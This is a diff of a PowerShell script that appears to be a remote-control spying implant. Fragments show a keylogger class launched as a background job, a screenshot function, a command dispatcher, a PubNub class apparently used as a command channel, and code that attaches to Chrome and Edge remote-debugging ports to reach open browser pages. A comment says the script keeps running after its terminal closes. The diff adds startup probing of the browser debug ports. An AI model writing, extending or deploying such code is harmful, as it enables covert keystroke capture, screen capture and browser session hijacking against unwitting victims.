@@ -1,6 +1,5 @@
-# 20261107-1339
+# 20261130-1339
 
-# Emulation.setFocusEmulationEnabled
 # Wait-Debugger
 
 Add-Type -AssemblyName System.Web
@@ -18,8 +17,6 @@ $scriptGuid = '70d8ab8e-fdb2-4076-9fd8-ba81c1be92e3' # Use a unique GUID for eac
 
 Add-Type -AssemblyName System.Windows.Forms
 Add-Type -AssemblyName System.Drawing
-
-# 20260925-1432
 
 # note: keeps running even after terminal closed down
 Add-Type -TypeDefinition '
@@ -163,7 +160,6 @@ function Take-Screenshot() {
 }
 
 function Get-FrontendUrls() {
-    return $script:clientws.GetTargets()
 }
 
 function Get-KeyboardLog() {
@@ -1217,9 +1213,7 @@ function Process-BuiltInCommand {
         isbase64=$true
     }
 
-    if ( $cmd.builtincmd -eq "GetFrontendUrls" ) {
-        $result = Get-FrontendUrls
-    } elseif ( $cmd.builtincmd -eq "ProcessCDP" ) {
+    if ( $cmd.builtincmd -eq "ProcessCDP" ) {
         $result = Process-CDP($cmd)
         $result
 
@@ -1451,12 +1445,12 @@ function Ping-DebugPort {
     param($debugport)
 
     try {
-        $targets = Invoke-RestMethod -Uri "http://localhost:$debugport/json" -ErrorAction Stop
+        $targets = Invoke-RestMethod -Uri "http://localhost:$debugport/json" -UserBasicParsing -ErrorAction Stop
+        $targets = $targets.Content | ConvertFrom-Json
     } catch [System.Net.WebException] {
-        Log-Msg "[R5P9]: $($_.Exception.Message)"
+        Log-Msg $_
         return $null
     }        
-
 
     # $targets | Select-Object title, id, webSocketDebuggerUrl
     $targets = $targets | Where-Object { $_.type -eq "page" }
@@ -2633,6 +2627,11 @@ class PubNub {
 $script:msedge_debugport = 9222
 $script:chrome_debugport = 9223
 
+$msedge_targets = Ping-DebugPort $script:msedge_debugport
+$chrome_targets = Ping-DebugPort $script:chrome_debugport
+
+<# --- #>
+
 $keyboardlogger = {
     try {
         [PowerShell.KeyLogger]::Main()
@@ -2718,18 +2717,3 @@ while ( $true ) {
 }
 
 exit
-
-<#
-if ( $null -eq $readtask ) {
-    $readbuf = [byte[]]::new($bufferSize)
-    $readtask = $reader.ReadAsync($readbuf, 0, $bufferSize, [System.Threading.CancellationToken]::None)
-}
-
-if ( $null -ne $readtask -and $readtask.IsCompleted ) {
-    $bytesRead = $readTask.GetAwaiter().GetResult()
-    $message = [System.Text.Encoding]::UTF8.GetString($buffer, 0, $bytesRead)
-    $hashobj = ConvertFrom-Json -InputObject $message -AsHashtable
-    $sendQueue.Add($hashobj)
-    $readtask = $null
-}
-#>
